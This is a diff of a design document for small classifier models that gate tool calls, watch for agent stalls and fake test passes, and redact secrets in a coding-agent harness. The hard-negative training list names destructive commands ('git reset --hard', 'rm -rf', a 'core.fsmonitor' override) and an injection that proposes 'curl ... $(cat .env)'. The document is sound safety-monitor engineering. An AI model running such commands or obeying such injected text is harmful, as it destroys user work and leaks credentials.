-Once `Zealot-Gate` validates our `bpe-train.coax` → `contaminate.coax` → `pack-doc.coax` → Cloud TPU PJRT `Dion3/Muon` training pipeline end-to-end, **Dragoons** step up to sequence generation:
-1. **`Dragoon-Draft-160M` (`Gemma 4` + `DSpark` Synthesis):** A 4-layer (`3` local/GDN + `1` global) autoregressive drafter that **cross-attends to `Qwen4-35B-A3B`'s KVs**, projects onto a **clustered `d × 4,096` code/JSON hot vocabulary** enforced by Psionic's compile-time `Q4DraftVocabView` (`psionic#1283`), and carries a learned **`ConfidenceHead`** (tokenwise TV-acceptance $1 - \frac{1}{2}\|p_{\text{draft}} - p_{\text{target}}\|_1$) so `draft-length.coax` dynamically truncates low-confidence draft tails.
-2. **`Dragoon-Compact-450M` (`Olmicro` `m450` Hybrid `4:1` `GDN+QSA`):** Built directly on `vendor/psionic/psionic/lib/olmicro-config.coax`'s `OlmicroSize.m450` spec—runs on an isolated background slot to compress spilled `100 KB` logs into structured TypeScript/JSON summaries, draft conventional commits, or predict next-cursor hunks in `<150 ms`.
+1. **Fast Fixed-Caste Prefix (`Positions 0..4`):** `<|q:route|> <|q:safety|> <|q:watchdog|> <|q:redact|> <|q:rsi|>` attend bidirectionally across the trusted/untrusted state segments in all layers, emitting all fixed classification logits in one pass.
+2. **Block-Sparse `state_sees_no_questions` Candidate Tail (`<|cand|> ... <|cand_end|>`):**
+   - When a `/v1/systemone` request supplies dynamic `questions` (up to `64` candidates per packed read—e.g., `12` host probes + `20` candidate files + `12` skills in [`turnBriefing.ts`](../../apps/psionic-code/src/systemone/turnBriefing.ts), `40` history chunks in `so.compaction.v1`, or `4–8` task requirements in [`containerTactics.ts`](../../apps/psionic-code/src/systemone/containerTactics.ts) `verify_judge`), `Zealot-Gate` appends `<|cand|> {question_and_candidate_slice} <|cand_end|>` spans after `<|seg:state_end|>`.
+   - **Exact Non-Leakage Mask & RoPE Reset:** `STATE` tokens attend only to `STATE` tokens (`state` never sees candidates); each `<|cand|_m>` span attends to `STATE` + `<|cand|_m>` (never to `<|cand|_{m' != m}>`), restarting RoPE positions at `STATE_LEN` for every candidate so score calibration is invariant to candidate ordering (`replay_determinism == 1.0`).
+   - **Shared Candidate Readouts on `<|cand|>`:**
+     - `h_cand_noul` (`1` calibrated logit → `[0, 1]`): answers arbitrary `SystemOneNoulQuestion`s (probe keep, file relevance/edit likelihood, skill match, requirement `R_i` verified).
+     - `h_cand_score4` (`4` ordinal logits → `0=omit | 1=one_line | 2=summary | 3=keep_verbatim`): answers `so.compaction.v1`'s 4-level query-aware meta-attention chunk scoring.
+     - `h_cand_choice` (`1` scalar compatibility logit per option span): scores arbitrary `SystemOneChoiceQuestion` option dictionaries via softmax across options of the same question.
+
+### 4.2 `Zealot-Watchdog` (Co-Resident Turn, Container-Phase & `/rsi` Overseer)
+- **What it kills:** Narration stalls (`stopReason: "end_turn"` with `0` tool calls), superficial green checks (`0` tests collected or `tsc` clean while target test fails), container read-only spin (`F7`), redundant `/tmp/test_*.py` script thrash (`Arm 2C` postmortem in `06-terminal-bench-41-strategy.md`), and unattributed `/rsi` shift failures.
+- **Co-Resident Outputs:**
+  - `h_gate_action` (`7`-way): `allow_stop | nudge_narration | nudge_unverified | one_shot_effort_boost | wrap_up_selftest_thrash | block_destructive | pause_blocked` + calibrated `p_complete`, `p_premature_stop`, `p_destructive`.
+  - `h_watchdog_state` (`4`-way): `healthy | repeat_spin | hang_risk | context_rot` + continuous `thrash_risk`.
+  - `h_rsi_mode` (`10`-way): `F1_PREMISE_DRIFT .. F10_INFRA_ENV_FAULT` taxonomy from `TERMINAL_BENCH_HILLCLIMBING_SPEC.md` §5.1.
+
+### 4.3 `Zealot-Redact` (Token-Level BIO Span Tagger for `⚡ /earn` & Zero-Egress Routing)
+- **What it kills:** Semantic secret/PII leaks in [`packages/trace-seller/src/preparer.ts`](../../packages/trace-seller/src/preparer.ts) (which deterministically scrubs `sk-*`, `oa_*`, PEM blocks, BIP-39 mnemonics, and `/Users/<name>`, but cannot catch bespoke passwords in connection strings, internal codenames, customer JSON fixtures, or non-`.internal` corporate hosts) and opaque unattributed cloud-egress blocks in [`router.ts`](../../apps/psionic-code/src/systemone/router.ts).
+- **Token-Level `7`-Tag BIO Head (`O | B/I-SECRET | B/I-PII | B/I-CORP_ID`):**
+  - Emits per-token BIO logits over `<|seg:user_orig|>`, `<|seg:context|>`, and `<|seg:candidate|>`.
+  - Sequence sensitivity probability derives cleanly via noisy-OR / max-pooling (`p_secrets = max_t (1 - P_t(O))`), surfacing **exact line/column span attributions** when `router.ts` clamps execution to `local/pq4a`, while `preparer.ts` replaces tagged spans (`P >= T_redact`) with `[REDACTED:zealot_secret]` before any ATIF trace reaches `dave-daemon` or public `/openagents/*` pages.
+
+### 4.4 `Zealot-Select` & `Zealot-Span`
+- **`Zealot-Select`:** Pairs a `768 → 256 → 128 → 64` Matryoshka dense head (`64d` binary Hamming `<0.4 ms` scan over `50k` repo chunks + `128d` Int4 cosine re-score) with a top-`32` `uint8` `SPLADE` sparse lexical head over `zealot-bpe-32k` so exact identifiers (`SessionLogTurnEvent`, `--dangerously-skip-permissions`) never blur.
+- **`Zealot-Span`:** Inserts `[LINE]` markers (`0..511`) and computes bilinear `(start_line, end_line, match_prob)` + `<|no_match|>` sink. Auto-snaps drifted `edit` `oldString` anchors only when $P \ge 0.985$ **and** AST delimiter/indentation balance passes; also scores per-line `keep_prob[i]` on `50 KB` build/test spills in `toolOutputShaper.ts`.
 
 ---
 
-## 5. Deep Blueprint for First Build: `Zealot-Gate` (`zealot-gate-96m-q8-v1`)
+## 5. Exact Hardware-Aligned Architecture & `.coax` Engineering Contracts (`zealot-base-96m`)
 
-### 5.1 Hardware-Aligned Architecture (`256`-MXU Pure + `fast-encoder.coax` Block-16)
+### 5.1 Parameter & `FeQ8` Byte-Budget Accounting (`<= 100 MB` Hard Gate in `psionic#1295`)
 
-Every matrix dimension is simultaneously a multiple of **`256`** (zero-padding utilization on `TPU v6e` Trillium & `TPU v7x` Ironwood `256×256` MXUs) and **`16`** (`fast-encoder.coax` `FE_BLOCK = 16` Int8 blocks & ARM NEON `int8x16_t` lanes):
+Every GEMM dimension is an exact multiple of **`256` / `128` / `64`** (`0%` tile-padding waste across `TPU v6e` Trillium / `v7x` Ironwood `256×256` MXUs, H100/Blackwell Tensor Cores, and Apple M-series AMX/SIMD).
 
-| Hyperparameter | `fe-tiny-v1` (Current Stand-In in `fast-encoder.coax`) | **`zealot-gate-96m-v1` (`Zealot-Gate`)** | Engineering Rationale |
+> **Important Parameter & Scale-Packing Note for `ZL-01` (`psionic#1293`) & `ZL-04` (`psionic#1295`):**  
+> At `d_model = 768` (`3 × 256`), `16` layers with a 3-matrix SwiGLU `d_ff = 2,048` (`3 × 768 × 2,048 = 4.72M`/layer + `2.36M` MHA = `7.08M`/layer) would total `113.2M` trunk + `25.2M` embeddings = **`138.4M` params** (`> 138 MB` Int8, breaching `psionic#1295`'s `<= 100 MB` disk gate!). Furthermore, `fast-encoder.coax`'s legacy `FeQ8` struct stores `f32 scales + f32 offsets` per `16` weights (`24 B / 16 params = 1.50 B/param`).  
+> To hit **`96.2M` params AND `<= 96.5 MB` on disk** with zero MXU padding waste:
+> - **Trunk Geometry (`96.2M` total params):** Use **`L = 16` layers with `d_ff = 1,280` (`5 × 256`, `0%` MXU waste -> `4.42M`/layer × `16` = `70.8M` trunk + `25.2M` `32k×768` embeddings = `96.0M` params)** *(or `L = 10` layers at `d_ff = 2,048` = `95.9M` params; `L = 16, d_ff = 1,280` is preferred for deeper 4-cycle `3:1` `{3, 7, 11, 15}` global mixing in `psionic#1293`)*.
+> - **Symmetric Per-Channel `FeQ8` Packing (`1.003 B/param`):** Drop the unused zero `offsets[]` array in `FeQ8` (`fast-encoder.coax:182` already asserts `o[i] == 0`) and store symmetric `[-127, 127]` `s8` weights with per-row `f16`/`f32` scales (`70.8M` trunk = **`71.0 MB`** + `25.17M` `u8` embeddings = **`25.3 MB`** + `< 0.3 MB` `f32`/`f64` heads = **`96.6 MB` raw / `~68 MB` zstd**).
+
+| Hyperparameter | `fe-tiny-v1` (Current Stand-In in `fast-encoder.coax`) | **`zealot-base-96m-v1` (`ZL-01` / `ZL-02`)** | Engineering Rationale |
 | --- | --- | --- | --- |
-| **Vocabulary (`V`)** | `64` | **`32,768`** (`128 × 256`) | Domain code+CLI byte-BPE (`bpe-train.coax`); `uint8` row-quantized to **`25.43 MB`** in `FeQ8`. |
-| **Hidden Width (`d_model`)** | `16` | **`768`** (`3 × 256`) | Zero-waste `256×256` TPU MXU tiling and `48` Int8 blocks of `16` per row. |
-| **Layers (`L`)** | `3` (`1` global, `2` local) | **`10`** (`7` local `W=128` + `3` global at `l ∈ {3, 7, 9}`) | Local sliding-window layers (`0,1,2, 4,5,6, 8`) keep `4,096`-token cost linear; global anchor layers (`3, 7, 9`) fuse full-sequence dependencies. |
-| **Attention Heads (`H × d_h`)** | `2 × 8` | **`12` heads × `64` dim** | Full bidirectional MHA (single-pass encoders have no KV cache, so MHA beats GQA on accuracy/param). |
-| **Query-Prefix Global Visibility** | None (mean pool) | **Positions `0..7` (`<|q:*|>`) attend globally in ALL `10` layers** | Every `<|q:*|>` caste token reads and writes the full sequence at every layer for `O(8T)` cost. |
-| **Norms & Logit Stability** | Parameterless LN | **Zero-Centered Pre-LN RMSNorm (`1e-6`) + Per-Head `QK-Norm`** | `qk-norm` prevents attention entropy collapse under `Muon`/`Dion3` LRs and `Int8` QAT. |
-| **FFN (`GeGLU`)** | `32` (`up = 64`) | **`2,048`** (`up_gate = 4,096 × 768`, `down = 768 × 2,048`) | `2,048 = 8 × 256`; GeGLU leads SwiGLU on bidirectional MLM encoders and reuses `FE_GELU_*` in `fast-encoder.coax`. |
-| **Positional Encoding** | None | **1D `RoPE`** (`10k` local / `100k → 500k` global) | Sharp local token-order syntax in `W=128` windows + clean `4,096`-token global generalization. |
-| **Artifact Footprint (`FeQ8`)** | `14.7 KB` | **`114.9 MB` uncompressed (`~76 MB` zstd)** | `25.43 MB` `uint8` embeddings + `88.49 MB` `s8`/scale trunk (`70.8M × 1.25 B`) + `<1 MB` `f64` heads. |
+| **Vocabulary (`V`)** | `64` | **`32,768`** (`128 × 256`, `zealot-bpe-32k`) | Lossless byte-level code/CLI/ANSI BPE (`bpe-train.coax`) + `256` raw byte tokens + reserved structural IDs (`0` `<unk>`). |
+| **Hidden Width (`d_model`)** | `16` | **`768`** (`3 × 256`) | Exact `256×256` MXU tiling and `48` SIMD `int8x16_t` lanes per row. |
+| **Layers (`L`) & `3:1` Mask** | `3` (`1` global, `2` local) | **`16`** (`12` local `W=256→512` + `4` global `{3, 7, 11, 15}`) | Four uniform `3:1` local-to-global cycles; unpadded varlen `cu_seqlens` flash attention (`0` `[PAD]` FLOPs). |
+| **Heads & Outlier Control** | `2 × 8`, parameterless LN | **`12 × 64` MHA + Pre-RMSNorm + `QK-RMSNorm` + Sigmoid Attn Gate + `x0` Value Skip** | `QK-RMSNorm` prevents `Dion3/Muon` logit spikes; **Sigmoid Attention Output Gate** suppresses `>1,000N` overtraining activation outliers for clean `Int8` dynamic activation QAT (`PTI-17`); `x0` skip (`muon.coax` `McRole.x0`) preserves token identity for BIO & line pointing. |
+| **FFN (`SwiGLU`)** | `32` (`GeGLU`) | **`d_ff = 1,280`** (`5 × 256`, zero-bias `W_gate, W_up, W_down`) | `96.0M` exact parameter budget (`<= 100 MB` `FeQ8`) with `100%` `256`-tile occupancy. |
+| **Positional Encoding** | None | **1D `RoPE`** (`θ = 10,000` Stage 1 @ `1K` → `θ = 50,000` Stage 2 @ `4K`) | Reset per packed document (`pack-doc.coax`) and per `<\|cand\|>` span in `state_sees_no_questions`. |
 
-### 5.2 Injection-Safe Structural Framing & Multi-Head Readout
+### 5.2 Mandatory `.coax` & Host Runtime Reconciliation (`M0` / `M1` Pre-Flight)
 
-Untrusted strings (`context`, `candidate`) are encoded with **`allow_special = false`** (`vendor/psionic/psionic/lib/qwen4/chat-encode.coax` pattern), while only the harness serializer emits structural token IDs (`32,740..32,767`):
+Inspecting the live `vendor/psionic/psionic/lib/` files identifies four concrete code gaps to close cleanly in `ZL-01` and `ZL-04`:
 
-```text
-Index 0..3 (Caste Queries): <|q:route|> <|q:safety|> <|q:watchdog|> <|q:rsi|>
-Segment 1 (Trusted Origin): <|seg:user_orig|> {immutable_original_user_requests} <|seg:end|>
-Segment 2 (Trusted State):  <|seg:state|> {mode, git_dirty, last_exit, tests_ran, todos, err_streak} <|seg:end|>
-Segment 3 (Turn Tail):      <|seg:context|> {latest_user_prompt_or_assistant_tail} <|seg:end|>
-Segment 4 (Candidate Op):   <|seg:candidate|> {tool_name + args_or_shell_ast_or_patch} <|seg:end|>
+1. **`fast-encoder.coax` Zero-Block & Constant-Row Quantization Semantics:** Currently `fe_quantize` (`fast-encoder.coax:200–206`) returns `FeStatus.number` whenever a 16-weight block is all zeros or an embedding row has zero variance—which routinely occurs on unused reserved special tokens after Stage 1 or under `cautious-wd` + QAT. `ZealotQ8` must explicitly encode all-zero rows/blocks as `(codes = 0, scale = 0.0)` and verify round-trip `dequantize == 0.0` in `#forall`.
+2. **Named SIMD/AMX & Public CoreML Numerical Profiles (Never Scalar `f64` in Prod):** Keep `fe-f64-reference-v1` as the exact `#authority` oracle, and add **`zealot-q8-simd-v1`** (`ARM NEON sdot` / `AMX` / `AVX-VNNI` + `f32` tiled `W=512` flash attention) plus optional macOS **`zealot-coreml-ane-v1`** strictly using **public `CoreML.framework` (`MLComputeUnitsCPUAndNeuralEngine`)** over power-of-two sequence buckets (`256 / 512 / 1024 / 2048 / 4096`) with content-addressed `~/.openagents/cache/zealot-mlmodelc/` disk caching (never private `AppleNeuralEngine.framework` in shipped Desktop builds, per [`ane-native-audit.md`](../../vendor/psionic/psionic/docs/ane-native-audit.md)).
+3. **In-Graph TPU StableHLO Backward + `Dion3` Emitter (`psionic/lib/tpu/zealot-train-graph.coax`):** Today `tpu/stablehlo.coax` emits forward Ergo/Qwen4 modules and `optim/muon.coax` is CPU `f64` (`10` rectangular Polar Express GEMMs). Emit the **entire `varlen MLM forward → VJP → replica all_reduce → Dion3` step inside StableHLO** so weights/momentum never leave TPU HBM:
+   - Use **`Dion3` stabilized `float16` (or `f32`) Gram Newton-Schulz with `t = 3` restart** (`10 → 4` rectangular GEMMs, `1.5–2.0×` faster step; **never cast $X X^\top$ to `bfloat16`**, whose mantissa creates negative Gram eigenvalues) + **`Per-Head Muon`** on `Q`/`K`/`V` slices (`36` `[64, 768]` blocks instead of one mixed `[2304, 768]` block) + `MeqMuon` `O(rows + cols)` variance equilibration.
+4. **Dedicated `psionic/lib/post-train/zealot-distill.coax`:** Existing `post-train/distill.coax` is a Qwen4 MOPD/imatrix policy planner; keep it untouched and put Zealot's multi-head temperature-KL + verifier-BCE + Brier + split-conformal calibration gates in `zealot-distill.coax`.
+
+### 5.3 Injection-Safe Framing, Deterministic Pre-Features & Truncation Defense
+
+1. **Token-ID Segmentation (`allow_special = false` on Untrusted Payloads):** Only the trusted Coax/TS serializer emits structural tags (`[CLS]`, `[SEP]`, `[GOAL]`, `[TURN]`, `[USER]`, `[MODEL]`, `[TOOL_CALL]`, `[TOOL_OUT]`, `[EXIT_CODE]`, `[DIFF]`, `[DIAG]`, `[FILE]`, `[CWD]`, `[BUDGET]`, `<|q:*|>`, `<|cand|>`). All user, file, MCP, and terminal strings encode with `allow_special = false` (`chat-encode.coax` invariant).
+2. **Pre-Encoded Deterministic AST & Provenance Taint Signals (`Layer-1 Dominance`):** Before encoding `<|seg:state|>`, deterministic TypeScript/Coax attaches `permissions.ts` structural flags (`ast_has_subshell`, `ast_has_eval`, `git_config_override`, `realpath_escapes_cwd`, `nfkc_homoglyph_detected`) and `TurnContext` taint (`UserAuthored | ToolObserved | ExternalMcp`). **Rule #1 (Episode 287):** Deterministic Layer-1 hard blocks (`CATASTROPHIC_SHELL_PATTERNS`, protected `.git/hooks` / `.ssh` paths) **dominate** `Zealot-Gate`—a Zealot verdict can tighten `allow → prompt/block`, **never** downgrade a deterministic Layer-1 block.
+3. **Strided `2K` Max-Risk Chunking on `> 4K` Scripts/Diffs:** Never run `.slice(0, 1500)` on `20 KB` `bash` heredocs, `execute_batch` scripts, or large patches (where an exfil payload at byte `14,000` would be silently truncated). Chunk inputs `> 4,096` tokens into `2,048`-token windows (`256`-token overlap) inside **one** `state_sees_no_questions` batch and reduce fail-closed via `p_destructive = max_chunk p_chunk` and `BIO_spans = union_chunk spans`.
+4. **Split-Conformal Abstention:** Calibrate split-conformal prediction sets on the `50k` held-out calibration split (`α_fn = 0.002`). Auto-`allow` ambiguous mutating commands only when `{allow}` is a singleton set; when `{allow, block}` co-occur (OOD command), abstain cleanly to `prompt_user` (interactive) or bounded verifier escalation (headless).
+
+---
+
+## 6. Stage-by-Stage Training Pipeline (`ZL-00` → `ZL-04`)
+
+### Stage 0 (`ZL-00` / `openagents#14998`) — `ExposureLedger` 3-Layer Decontamination & `zealot-bpe-32k`
+1. **3-Layer Hard Rejection (`contaminate.coax`):** Index every prompt, reference patch, test file, Dockerfile, and target commit across **Terminal-Bench 2.0 (`104`), Terminal-Bench 4.1 (`51` across `tb41_dev` / `tb41_confirm` / `tb41_vault`), SWE-bench Verified/Pro, LiveCodeBench, SciCode, CyberGym, and `evals/`**. Reject on exact SHA-256, 13-gram MinHash (`Jaccard >= 0.50`), or repo/commit ancestry; emit signed `exposure-ledger-receipt.json` (`0` leaks).
+2. **`zealot-bpe-32k` (`bpe-train.coax`):** Train `32,768`-token byte-level BPE over a `20 GB` stratified code/diff/ANSI/JSON-RPC sample (`55%` code incl. Coax/TS/Rust/Python/C/Shell, `25%` ANSI terminal logs + unified diffs + tracebacks, `10%` MCP/ACP/OpenAPI JSON schemas, `10%` technical docs), enforcing `100%` `#forall` lossless `decode(encode(bytes)) == bytes` round-trip (`0` `<unk>`).
+
+### Stage 1 (`ZL-01` / `psionic#1293`) — `100B`-Token From-Scratch Pretraining (`Spot TPU v6e-8` / `8× H100`)
+- **Permissive Clean-License Mix (`Apache-2.0 / MIT / BSD / CC0`):** `45%` source code, `25%` commit + `git diff -W` pairs, `15%` CI/compiler/test logs, `10%` CLI/JSON-RPC/MCP schemas, `5%` RFCs & CVE/GHSA advisories.
+- **Unpadded Varlen Span MLM (`seq_len = 1,024`, `pack-doc.coax`):** `p_mask = 0.25`, `span_len ~ geom(3.0)`, `100%` `[MASK]` replacement (zero BERT `10%` random-token corruption) + `1e-5` `z-loss`.
+- **Schedule & Spot Resilience:** Global batch `2,097,152` tok/step (`47,684` steps), `Dion3 / Per-Head Muon` (`lr = 0.02`, `cautious-wd = 0.01`) + `AdamW` (`3e-4`) under `WSD` (`2,000` warmup, `38,000` stable, `7,684` `1-sqrt` decay; `SkipStep` 128-window spike guard; GCS checkpoint every `500` steps = `<= 6 min` Spot preemption window; archive step-`40,000` pre-decay checkpoint).
+
+### Stage 2 (`ZL-02` / `psionic#1294`) — `4K` Harness-Native Midtraining & Early QAT Warmup (`15B` Tokens)
+- Branch from step `40,000` at `seq_len = 4,096` (`RoPE θ: 10k → 50k`, `W: 256 → 512`) over `50%` Ch 247-clean `ATIF-v2.0` coding trajectories (`tb41_dev`-only + synthetic repos; **zero `tb41_confirm` or `tb41_vault`**), `35%` multi-file repo symbol spans, and `15%` Stage-1 anti-forgetting replay.
+- Freeze reusable BF16 trunk **`zealot-base-96m-v1`** (`~1,500` tokens/param total exposure, protected from the `>1,000N` PTQ cliff by Sigmoid Attention Gating + cautious weight decay).
+
+### Stage 3 (`ZL-03` / `openagents#14999`) — Verifier-Anchored Teacher Dataset, Hard Negatives & License Fencing
+- **Ground-Truth Verifiers First:** Anchor `2,000,000` turn/candidate/BIO states on deterministic post-turn outcomes (`exit_code`, pytest/vitest/`coax test` pass, `git diff` AST validity, `permissions.ts` escape oracle, planted secret spans).
+- **100% OpenAgents API Routing + Clean-Room Apache-2.0 Weight Fencing:**
+  - Per `AGENTS.md`, **100% of cloud teacher/audit inference routes exclusively through `https://openagents.com/api/v1`**.
+  - **License Fence for Public Apache-2.0 Weights (`OpenAgents/zealot-*`):** Generate soft distillation logits pumped into the redistributed `zealot-gate-96m-q8-v1` weights from **permissively licensed open-weight teachers** (`Qwen4-35B-A3B` Apache-2.0 + `DeepSeek-V4.1-Flash` MIT + `Gemma 4 31B` Apache-2.0 served via Psionic / OpenAgents API) + deterministic verifiers, while using proprietary frontier models (`google/gemini-4-{carbon,neon}` via `https://openagents.com/api/v1`) as **held-out `ZealotGate-Bench` calibration & disagreement auditors** (or ToS-verified labeling tiers) so the released Hugging Face & BEP-52 weights carry unambiguous **Apache-2.0** provenance.
+- **Automated Adversarial Hard-Negative Generator (`>= 300,000` Counterfactual Pairs, `3×–5×` Focal Weight):**
+  1. `premature_stop_partial_fix` (fixed 2/3 requirements + polished *"All done!"* summary vs. full fix).
+  2. `superficial_green` (`tsc --noEmit` `0` or `0 tests collected` while target suite fails vs. verified green test).
+  3. `destructive_shortcut` (`git reset --hard`, `--no-verify`, `$DIR`-expanded `rm -rf`, `git -c core.fsmonitor=...` vs. `rm -rf dist/` or `git status`).
+  4. `poll_spin_and_selftest_thrash` (3–5× identical failing probe or writing 4 redundant `/tmp/test_*.py` scripts vs. targeted edit).
+  5. `hallucinated_tool_or_drifted_span` (wrong CLI flag despite `--help` in context; 3-line indented hunk drift).
+  6. `prompt_injection_and_subtle_exfil` (`[TOOL_OUT]` / `README.md` injection proposing `curl ... $(cat .env)` or unstructured DB URI password leak vs. `rg "AWS_SECRET" src/`).
+
+### Stage 4 (`ZL-04` / `psionic#1295`) — Multi-Head + `<|cand|>` + BIO Distillation, `FeQ8` QAT & Calibration
+- Jointly train `Zealot-Gate` (`fixed heads` + `state_sees_no_questions` `<|cand|>` `noul`/`score_4`/`choice`), `Zealot-Watchdog`, and `Zealot-Redact` (`BIO` spans) under:
+  $$\mathcal{L} = 0.7\,T^2\,\mathrm{KL}\!\left(p_{\text{teacher}}^{(T)} \,\|\, p_{\text{zealot}}^{(T)}\right) + 0.3\,\mathrm{BCE}(y_{\text{verifier}}, z_{\text{zealot}}) + 0.1\,\mathrm{Brier} + \mathcal{L}_{\text{BIO}}$$
+- Run final `20%` of steps under **`FeQ8` QAT** (symmetric per-channel `s8` weights + dynamic per-token `s8` activations via STE), fit per-head `T_cal` + split-conformal thresholds on `50,000` unseen `calibration` turns, and pass all hard gates (`<= 100 MB` disk, `ECE <= 0.020` [target `<= 0.015`], `Brier <= 0.060`, `FE_CARD_KL <= 0.001` vs BF16, `<= 1.0%` false-stop, `>= 99.5%` destructive recall @ `<= 0.2%` benign false-block, `< 2.5 ms` Apple Silicon `P99`).
+
+---
+
+## 7. Rapid Testing & Terminal-Bench 4.1 (`TB 4.1`) Evaluation Architecture
+
+### 7.1 Why Zealot Evaluation Pairs a `< 15s` Counterfactual Loop With Closed-Loop `TB 4.1`
+
+In [`06-terminal-bench-41-strategy.md`](../../apps/psionic-code/docs/06-terminal-bench-41-strategy.md) §2C, *"Falsified Arm 0"* proved that a classifier with high static single-turn accuracy can still **degrade multi-round coding throughput `-68%`** (`DEAD-TB-009`, pinning `effort=high` on every read round). Conversely, running a 35-minute Docker sweep for every checkpoint or threshold tweak is 100× too slow.
+
+We therefore bind Zealot directly into the canonical [`TERMINAL_BENCH_HILLCLIMBING_SPEC.md`](../../evals/terminal-bench/TERMINAL_BENCH_HILLCLIMBING_SPEC.md) Ch 247 / Ch 274 framework via a **5-Rung Cost-Gated Funnel** where **Rungs `-1` and `0` run in `< 20 seconds` at `\$0.00` LLM/Docker cost**:
+
+```mermaid
+flowchart TD
+    CKPT["Candidate Zealot Checkpoint (.q8) or PolicyManifest"] --> RM1
+    RM1["Rung -1: Zealot-MicroBench (< 2s, $0.00, CPU)\n2,000 Ch-247-clean probes: AST escapes, BIO /earn spans, hunk pointers,\nECE <= 0.015, Brier <= 0.06, FE_CARD_KL <= 0.001, P99 <= 2.5ms"]
+    RM1 -->|"Pass"| R0["Rung 0: Counterfactual ATIF-v2.0 Replay (< 15s, $0.00 LLM)\nRe-scores 100+ retained tb41_dev & host decisionFrames + coax mutate (0 survivors)\nChecks first_bad_seq Rescue Rate + DEAD-TB-009 Effort-Bloat Tripwire"]
+    RM1 -->|"Fail"| REJ["Log Negative Receipt in experiment_ledger.jsonl"]
+    R0 -->|"Pass (0 retained regressions)"| R1["Rung 1: Canary-8 Paired ABBA (~8 min, $0.00 local)\nrun-psionic-code-tb41.mjs --split tb41_dev_canary8\nPQ4A Alone <-> PQ4A + Zealot (Snapshot B inv=0, Wald SPRT bailout n10-n01 >= 3)"]
+    R0 -->|"Fail / Effort Bloat"| REJ
+    R1 -->|"Net >= 0 passes OR -15% Turns/T_agent"| R2["Rung 2: Dev-24 + Anchor-12 + Leave-One-Head-Out Ablation (~35 min)\ntb41_dev (24) + tb2_anchor12_dev (12) + --ablation with-without per caste head"]
+    R1 -->|"SPRT Futility"| REJ
+    R2 -->|"Beats Champion on L(pi)"| R3["Rung 3: Blind Confirm-15 Quarantine Gate (Judge Only)\ntb41_confirm (15 unseen tasks x k=3 = 45 paired ABBA trials)\nolmicro_sidecar_quarantine_admit + Exact McNemar & 10k Cluster Bootstrap"]
+    R2 -->|"Ablation Fails"| REJ
+    R3 -->|"All 4 Ch 274 Gates Green"| SHIP["Promote Champion + Emit Signed NIP-OPT\nStream Live Receipt to /openagents/psionic-zealot"]
+    R3 -->|"Quarantined"| REJ
 ```
 
-| Query Token | Head ID | `systemOneDecision.ts` Wire Type | Output Classes / Probability | `PsionicEngine` Consumer |
-| --- | --- | --- | --- | --- |
-| `<|q:route|>` | `h_complexity` | `choice` (`4`) | `trivial \| routine \| multi_file \| architecture_or_debug` | `router.ts` (`TaskComplexity`) |
-| `<|q:route|>` | `h_domain` | `choice` (`5`) | `coding \| research \| ops \| security \| general` | `router.ts` (`TaskDomain`) |
-| `<|q:route|>` | `h_effort` | `choice` (`3`) | `low \| high \| xhigh` (empirical cost-optimal `pass@1`) | `router.ts` (`ReasoningEffortProfile`) |
-| `<|q:route|>` | `h_secrets` | `noul` (`[0,1]`) | Calibrated `P(secrets_or_pii)` | `router.ts` fail-closed zero-cloud-egress wall |
-| `<|q:safety|>` | `h_tool_safety` | `choice` (`4`) + `noul` | `allow_safe \| ask_mutating \| deny_destructive_or_exfil \| deny_injection_mismatch` | `decisionGatePolicies.ts` (`evaluateToolSafetyDecision` & Guardian V3 `evaluateEscalationDecision`) |
-| `<|q:watchdog|>` | `h_watchdog` | `choice` (`6`) | `accept_stop \| nudge_narration \| nudge_unverified \| escalate_loop \| suppress_punt \| pause_blocked` | `stallWatchdog.ts` & `goalMode.ts` (`evaluateGoalCompletionDecision`) |
-| `<|q:rsi|>` | `h_rsi_mode` | `choice` (`RsiFailureMode`) | Root-cause failure taxonomy on aborted/failed turns | `decisionGatePolicies.ts` (`classifyRsiFailureDecision`) |
+### 7.2 `SO-09`: Upgrading `replayOptimizer.ts` for Live Counterfactual Model Re-Scoring
+
+Today [`replayOptimizer.ts`](../../apps/psionic-code/src/systemone/replayOptimizer.ts) only re-thresholds *already-recorded scalar probabilities* inside `ComponentTraceSpan`—it cannot run a **new** Zealot binary over historical traces because [`manifest.ts`](../../apps/psionic-code/src/systemone/manifest.ts) only stores `inputSummary?: string`.
+
+**Concrete Upgrade (`SO-09`):**
+1. **Persist Secret-Scrubbed `DecisionReplayFrame` on `tb41_dev` & Opt-In Dev Traces:** Extend `ATIF-v2.0` `extensions["openagents.systemone"]` with bounded (`<= 4 KB`/span), `preparer.ts`-scrubbed `decision_frames[]`:
+   ```ts
+   export const DecisionReplayFrame = Schema.Struct({
+     spanId: Schema.String,
+     kind: PolicyComponentKind,
+     turnNumber: Schema.Number,
+     roundNumber: Schema.Number,
+     stateSegment: Schema.Record(Schema.String, Schema.Unknown),
+     candidateSpans: Schema.optionalKey(Schema.Array(Schema.String)),
+     firstBadSeq: Schema.optionalKey(Schema.Number),
+     failureCode: Schema.optionalKey(Schema.String) // F1..F10 from autopsy
+   })
+   ```
+2. **Three Instant Counterfactual Metrics (`psi replay-policy --zealot <path>` in `< 15s`):**
+   - **`First-Bad-Seq Rescue Rate`:** Across failed `tb41_dev` trajectories (`html-js-filter` Round-4 `F6` prose stop, `session-window-debug` Round-6 `F7` read spin & Round-18 uncovered `gc.py` timer requirement), measures % of failures where the candidate Zealot fires the exact corrective action *at or before `first_bad_seq`*.
+   - **`DEAD-TB-009` False-Brake / Effort-Bloat Tripwire:** Automatically rejects any checkpoint or threshold configuration that triggers `effort = high` on `> 25%` of read-only container rounds or false-blocks tools on winning trajectories (`retained_regressions == 0`).
+   - **`Sidecar Wall-Time Delta`:** Computes exact wall-clock seconds saved per trajectory vs. `Nemotron-3.5-Decision-8B` (`e.g., 41.0s → 0.024s`).
 
 ---
 
-## 6. Stage-by-Stage Training Pipeline (`Stage 0` → `Stage 4`)
+## 8. Interactive Visual Evaluation Workbench (`ZealotEvalWorkbench` — Dual-Surface Rollout)
 
-### Stage 0 — `ExposureLedger` Decontamination & `32k` Byte-BPE (`<1 Hour`)
-1. **3-Tier Decontamination (`vendor/psionic/psionic/lib/post-train/contaminate.coax`):** Hard-reject any file/commit/trajectory with repo-slug, SHA-prefix, or 13-gram Karp-Rabin overlap against `TerminalBench2_0`, `TerminalBench4_0`, `SweBenchVerified`, `OaShootoutV1`, or `OaDesktopBench`.
